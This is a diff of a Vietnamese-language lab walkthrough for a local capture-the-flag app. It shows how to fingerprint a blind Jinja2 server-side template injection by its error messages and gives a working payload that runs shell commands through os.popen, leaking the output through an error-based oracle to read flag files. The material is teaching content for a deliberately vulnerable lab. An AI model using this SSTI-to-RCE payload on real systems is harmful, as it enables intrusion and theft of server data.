@@ -48,18 +48,35 @@ Cùng một ô mà biểu thức template gây **lỗi** còn chữ thường th
 > **Burp embedded browser**. Target là **HTTP localhost** → **KHÔNG cần cài CA cert**.
 > Tắt Intercept, để **Proxy → HTTP history** ghi lại traffic.
 
+### 3.1 Bắt request & mở Repeater
+
 1. **Bắt request trong Proxy history:** duyệt MangaVerse qua Burp; ô search phát ra chính endpoint bạn đã thấy ở Bước 2:
    ```http
    GET /render?content=berserk HTTP/1.1
    Host: localhost:5000
    ```
-2. **Gửi tới Repeater:** chuột phải request → **Send to Repeater** (Ctrl+R). Từ đây chỉ sửa tham số `content` và bấm **Send**, đọc **Response**.
-3. **Fingerprint** (đọc status ở panel Response):
-   - `content={{ 7*'7' }}` → **200** (render OK ngầm — blind).
-   - `content={{ 7/'0' }}` → **500**, body `unsupported operand type(s) for /: 'int' and 'str'` → **Python/Jinja2**.
-4. **Exfil qua oracle `[].index(...)`** (URL-encode payload — Burp: bôi đen → Ctrl+U):
-   - `{{ [].index(config.__class__.__init__.__globals__['os'].popen('cat /app/secret/flag_task2.txt').read()) }}` → 500, body chứa `FLAG{SSTI_BASIC…}`.
-   - Đổi lệnh sang `cat /flag_rce.txt` → 500, body chứa `FLAG{RCE_0wn3d…}` (RCE).
+2. Chuột phải → **Send to Repeater** (Ctrl+R). Từ đây chỉ sửa tham số `content`, bấm **Send**, đọc **Response**.
+
+### 3.2 Fingerprint template engine — bằng chữ ký LỖI (vì blind)
+
+Fingerprint kinh điển dựa vào **nhìn output** (`{{7*7}}`→`49`; `{{7*'7'}}`→`7777777` = Jinja2 vs `49` = Twig). Ở đây **blind** — server nuốt output (mọi payload hợp lệ đều trả 200 "Update dữ liệu thành công"), nên phải đọc **thông báo lỗi**. Gửi lần lượt trong Repeater:
+
+| `content=` | Response | Suy ra |
+| --- | --- | --- |
+| `{{7*7}}` , `{{7*'7'}}` | 200 (nuốt output) | KHÔNG fingerprint được bằng output → chuyển sang chữ ký lỗi |
+| `${7*7}` , `<%= 7*7 %>` | 200, không lỗi | engine KHÔNG dùng `${}`/`<%=` → loại Freemarker/Thymeleaf (Java), ERB/EJS (Ruby/JS) |
+| `{{` (thiếu đóng) | 500 `unexpected 'end of template'` | dùng delimiter `{{ }}` + phrasing Jinja2 |
+| `{% bad %}` | 500 `Encountered unknown tag 'bad'.` | **chữ ký Jinja2** (Django: `Invalid block tag`; Twig: `Unknown "bad" tag`) |
+| `{{7/'0'}}` | 500 `unsupported operand type(s) for /: 'int' and 'str'` | **TypeError native của Python** → backend Python → loại Twig (PHP) |
+| `{{7/0}}` | 500 `division by zero` | `ZeroDivisionError` của Python |
+
+**Kết luận:** delimiter `{{ }}`/`{% %}` gây lỗi (còn `${}`/`<%=` thì không) + thông báo lỗi **mang tên kiểu Python** ⇒ **Jinja2 (Python)**. Bài học blind: **ngôn ngữ của lỗi tố cáo backend** — không cần thấy output vẫn chốt được engine.
+
+### 3.3 Exfil qua oracle `[].index(...)`
+
+URL-encode payload (Burp: bôi đen → Ctrl+U):
+- `{{ [].index(config.__class__.__init__.__globals__['os'].popen('cat /app/secret/flag_task2.txt').read()) }}` → 500, body chứa `FLAG{SSTI_BASIC…}`.
+- Đổi lệnh sang `cat /flag_rce.txt` → 500, body chứa `FLAG{RCE_0wn3d…}` (RCE).
 
 > **Fallback không cần Burp (`curl`):**
 > ```bash
